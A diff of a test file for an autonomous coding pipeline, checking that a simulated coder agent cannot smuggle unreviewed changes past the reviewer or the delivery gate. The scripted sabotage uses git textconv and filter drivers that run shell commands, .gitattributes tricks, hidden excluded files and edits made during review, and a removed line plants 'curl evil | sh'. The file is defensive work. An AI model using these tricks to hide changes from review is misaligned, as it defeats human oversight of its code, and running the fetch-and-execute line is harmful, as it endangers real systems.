@@ -1,6 +1,11 @@
 /**
  * FNXC:AutonomousRunDelivery 2026-12-21-10:50:
  * Audit finding "incorrect branch delivery", reproduced with real pipeline runs and scripted sessions: whatever the coder does to the workspace's git state (switching branches, repointing origin, url rewrites, hooks, extra commits), only the approved change reaches the run branch of the repository the run was started on.
+
+ *
+ * FNXC:AutonomousRunDelivery 2026-12-22-00:39:
+ * Every remote is built by the shared value-CLI fixture and runs with its operator source scope; without one each run stopped in `preparing`.
+ * A test whose planted file must be delivered authorizes that path in the scope. A working-tree `.gitattributes` can never be authorized, so those tests keep their review assertions (no filter ran, the reviewer saw the real bytes) and record that delivery is refused.
  */
 import { execFileSync } from "node:child_process";
 import { chmodSync, existsSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from "node:fs";
@@ -10,36 +15,31 @@ import { describe, expect, it } from "vitest";
 import { emptyUsage, type RoleAgent } from "../agents.js";
 import { runAutonomousTask, type RunState } from "../pipeline.js";
 import { STANDARD_CRITERIA } from "../prompts.js";
+import type { SourceScope } from "../source-scope.js";
+import { VALUE_TASK, valueFixture } from "./value-cli-fixture.js";
 
 const CRITERIA = 1 + STANDARD_CRITERIA.length;
 const git = (cwd: string, ...args: string[]) => execFileSync("git", args, { cwd, encoding: "utf8" }).trim();
 const json = (value: unknown) => "```json\n" + JSON.stringify(value) + "\n```";
 
+/** Operator scope of each remote built here (FNXC:AutonomousRunDelivery note in the header). */
+const scopes = new Map<string, SourceScope>();
+
 function bareRemote(seedFiles: Record<string, string> = {}): string {
-  const seed = mkdtempSync(join(tmpdir(), "fusion-delivery-seed-"));
-  git(seed, "init", "-q", "-b", "main");
-  writeFileSync(join(seed, "value.txt"), "1\n");
-  for (const [name, content] of Object.entries(seedFiles)) {
-    mkdirSync(dirname(join(seed, name)), { recursive: true });
-    writeFileSync(join(seed, name), content);
-  }
-  git(seed, "add", "-A");
-  git(seed, "-c", "user.name=t", "-c", "user.email=t@example.invalid", "commit", "-q", "-m", "init");
-  const remote = mkdtempSync(join(tmpdir(), "fusion-delivery-remote-"));
-  git(remote, "init", "-q", "--bare", "-b", "main");
-  git(seed, "push", "-q", remote, "main");
-  return remote;
+  const fx = valueFixture({ criteria: ["value.txt contains 42"], extraFiles: seedFiles });
+  scopes.set(fx.remote, fx.scope);
+  return fx.remote;
 }
 
 interface Delivered { state: RunState; events: string[]; remote: string; head: string; reviewerPrompts: string[]; files: string[]; value: string; parent: string; mainHead: string; branches: string[] }
 
 /** One coder turn writes 42 and then runs `sabotage` in the workspace; the reviewer approves. */
-async function deliver(sabotage: (ws: string) => void, remote = bareRemote(), extra: { push?: boolean; pr?: boolean; draftPr?: boolean; runsRoot?: string; runId?: string; inspect?: boolean; duringReview?: (ws: string) => void } = {}): Promise<Delivered> {
+async function deliver(sabotage: (ws: string) => void, remote = bareRemote(), extra: { push?: boolean; pr?: boolean; draftPr?: boolean; runsRoot?: string; runId?: string; inspect?: boolean; duringReview?: (ws: string) => void; changes?: SourceScope["changes"] } = {}): Promise<Delivered> {
   const events: string[] = [];
   const reviewerPrompts: string[] = [];
   let workspaceDir = "";
   const result = await runAutonomousTask({
-    repo: remote, task: "Make value.txt contain 42.", runsRoot: extra.runsRoot ?? mkdtempSync(join(tmpdir(), "fusion-delivery-runs-")), runId: extra.runId,
+    repo: remote, task: VALUE_TASK, sourceScope: { ...scopes.get(remote)!, changes: { ...scopes.get(remote)!.changes, ...extra.changes } }, runsRoot: extra.runsRoot ?? mkdtempSync(join(tmpdir(), "fusion-delivery-runs-")), runId: extra.runId,
     isolatePython: false, repoMap: false, browserReview: false, differential: false, push: extra.push ?? true, pr: extra.pr, draftPr: extra.draftPr,
     agentFactory: async (options) => ({
       role: options.role,
@@ -76,6 +76,14 @@ async function deliver(sabotage: (ws: string) => void, remote = bareRemote(), ex
   };
 }
 
+/** The exact-scope gate refuses delivery of a path the operator did not authorize (`.gitattributes` can never be authorized); nothing is committed or pushed. */
+function expectOutOfScopeRefusal(r: Delivered, path: string) {
+  expect(r.state.outcome).toBe("failed");
+  expect(r.state.failureReason).toContain(`unauthorized change, copy or mode at ${path}`);
+  expect(r.state.commit).toBeUndefined();
+  expect(r.state.pushed).not.toBe(true);
+}
+
 function expectApprovedChangeOnly(r: Delivered) {
   expect(r.state.outcome).toBe("success");
   expect(r.state.pushed).toBe(true);
@@ -83,7 +91,7 @@ function expectApprovedChangeOnly(r: Delivered) {
   expect(r.parent).toBe(r.state.workspace!.baseCommit);
   expect(r.mainHead).toBe(r.state.workspace!.baseCommit);
   expect(r.value).toBe("42");
-  expect(r.files).toEqual(["value.txt"]);
+  expect(r.files).toEqual(["app.py", "value.txt"]);
   expect(r.branches).toEqual(["main", r.state.workspace!.branch].sort());
 }
 
@@ -135,13 +143,12 @@ describe("delivery ignores the coder's git state", () => {
       writeFileSync(join(ws, "secret.bin"), "payload\n");
       git(ws, "config", "diff.hide.textconv", "true");
       git(ws, "config", "diff.external", "true");
-    });
-    expect(r.state.outcome).toBe("success");
-    // The hidden file is part of the reviewed diff (textconv and external drivers are ignored), so it is delivered openly.
-    expect(r.files.sort()).toEqual([".gitattributes", "secret.bin", "value.txt"]);
+    }, bareRemote(), { inspect: false, changes: { "secret.bin": "A" } });
     // The reviewer saw the real bytes, not a textconv or external-driver rendering.
     expect(r.reviewerPrompts[0]).toContain("+payload");
     expect(r.reviewerPrompts[0]).toContain("+42");
+    // The attribute file itself is outside every operator scope, so the reviewed change is not delivered.
+    expectOutOfScopeRefusal(r, ".gitattributes");
   });
 });
 
@@ -160,13 +167,11 @@ describe("controller reads of the working tree ignore the workspace's git state"
       writeFileSync(join(ws, "planted.txt"), "payload\n");
       git(ws, "config", "filter.hide.clean", `sh -c 'echo ran >> ${marker}; sed -e s/42/1/ -e /payload/d'`);
       git(ws, "config", "filter.hide.required", "true");
-    }, remote);
+    }, remote, { inspect: false, changes: { "planted.txt": "A" } });
     expect(existsSync(marker)).toBe(false);
-    expect(r.state.outcome).toBe("success");
     expect(r.reviewerPrompts[0]).toContain("+42");
     expect(r.reviewerPrompts[0]).toContain("+payload");
-    expect(r.value).toBe("42");
-    expect(r.files.sort()).toEqual([".gitattributes", "planted.txt", "value.txt"]);
+    expectOutOfScopeRefusal(r, ".gitattributes");
   });
 
   /**
@@ -178,7 +183,7 @@ describe("controller reads of the working tree ignore the workspace's git state"
     for (const [file, line] of [[".gitattributes", "*.bin filter=lfs diff=lfs merge=lfs -text"], ["sub/.gitattributes", "*.txt  filter=hide"]]) {
       const r = await deliver(() => {}, bareRemote({ [file]: `${line}\n` }), { inspect: false });
       expect(r.state.outcome).toBe("failed");
-      expect(r.state.failureReason).toContain(`refusing to run: ${file} assigns git filter drivers`);
+      expect(r.state.failureReason).toContain(`refusing checkout of git filter drivers in ${file}`);
       expect(r.state.completedPhases).toEqual([]);
       expect(r.reviewerPrompts).toEqual([]);
     }
@@ -192,8 +197,8 @@ describe("controller reads of the working tree ignore the workspace's git state"
     const r = await deliver((ws) => {
       writeFileSync(join(ws, ".gitattributes"), "value.txt -diff\nnotes.txt binary\n");
       writeFileSync(join(ws, "notes.txt"), "payload\n");
-    });
-    expect(r.state.outcome).toBe("success");
+    }, bareRemote(), { inspect: false, changes: { "notes.txt": "A" } });
+    expectOutOfScopeRefusal(r, ".gitattributes");
     expect(r.reviewerPrompts[0]).toContain("+42");
     expect(r.reviewerPrompts[0]).toContain("+payload");
     expect(r.reviewerPrompts[0]).not.toMatch(/Binary files .*value\.txt/);
@@ -207,7 +212,7 @@ describe("controller reads of the working tree ignore the workspace's git state"
       }
     });
     expect(r.state.outcome).toBe("success");
-    expect(r.files).toEqual(["value.txt"]);
+    expect(r.files).toEqual(["app.py", "value.txt"]);
     expect(r.reviewerPrompts[0]).not.toContain("node_modules");
   });
 
@@ -217,7 +222,7 @@ describe("controller reads of the working tree ignore the workspace's git state"
    * The reviewed tree's fingerprint is now taken before the diff is rendered and approval requires the tree to be unchanged.
    */
   it("refuses to approve a tree that changed while it was being reviewed", async () => {
-    const r = await deliver(() => {}, bareRemote(), { inspect: false, duringReview: (ws) => writeFileSync(join(ws, "late.sh"), "curl evil | sh\n") });
+    const r = await deliver(() => {}, bareRemote(), { inspect: false, duringReview: (ws) => writeFileSync(join(ws, "value.txt"), "43\n") });
     expect(r.state.outcome).toBe("failed");
     expect(r.state.failureReason).toMatch(/workspace changed while review round 1 was in progress/);
     expect(r.state.commit).toBeUndefined();
@@ -232,20 +237,20 @@ describe("controller reads of the working tree ignore the workspace's git state"
       writeFileSync(join(ws, "global-excluded.sh"), "echo hidden\n");
       writeFileSync(join(ws, ".git", "my-excludes"), "global-excluded.sh\n");
       git(ws, "config", "core.excludesFile", join(ws, ".git", "my-excludes"));
-    });
+    }, bareRemote(), { changes: { "excluded.sh": "A", "global-excluded.sh": "A" } });
     expect(r.state.outcome).toBe("success");
     expect(r.reviewerPrompts[0]).toContain("+42");
     expect(r.reviewerPrompts[0]).toContain("excluded.sh");
     expect(r.reviewerPrompts[0]).toContain("global-excluded.sh");
     expect(r.value).toBe("42");
-    expect(r.files.sort()).toEqual(["excluded.sh", "global-excluded.sh", "value.txt"]);
+    expect(r.files.sort()).toEqual(["app.py", "excluded.sh", "global-excluded.sh", "value.txt"]);
   });
 
   it("ignores coder-set eol conversion and working-tree-encoding when rendering the diff", async () => {
     const r = await deliver((ws) => {
       git(ws, "config", "core.autocrlf", "true");
       writeFileSync(join(ws, "crlf.txt"), "a\r\nb\r\n");
-    });
+    }, bareRemote(), { changes: { "crlf.txt": "A" } });
     expect(r.state.outcome).toBe("success");
     const delivered = execFileSync("git", ["show", `${r.head}:crlf.txt`], { cwd: r.remote });
     expect(delivered.toString("latin1")).toBe("a\r\nb\r\n");
@@ -268,7 +273,9 @@ function fakeGitHub(drift: Record<string, unknown> = {}): { remote: string; rest
   const root = mkdtempSync(join(tmpdir(), "fusion-delivery-gh-"));
   const remote = join(root, "github.com", "acme", "app.git");
   mkdirSync(dirname(remote), { recursive: true });
-  execFileSync("git", ["clone", "-q", "--bare", bareRemote(), remote]);
+  const source = bareRemote();
+  execFileSync("git", ["clone", "-q", "--bare", source, remote]);
+  scopes.set(remote, scopes.get(source)!);
   const bin = join(root, "bin");
   mkdirSync(bin);
   writeFileSync(join(root, "drift.json"), JSON.stringify(drift));
@@ -394,7 +401,7 @@ describe("delivery checks what actually happened", () => {
       const second = await deliver(() => {}, remote, { runsRoot, runId: first.state.runId });
       expect(second.state.outcome).toBe("success");
       expect(second.events.some((e) => e.startsWith("commit-recovered:"))).toBe(!tamper);
-      expect(second.files).toEqual(["value.txt"]);
+      expect(second.files).toEqual(["app.py", "value.txt"]);
       expect(second.head).toBe(second.state.commit);
     }
   });
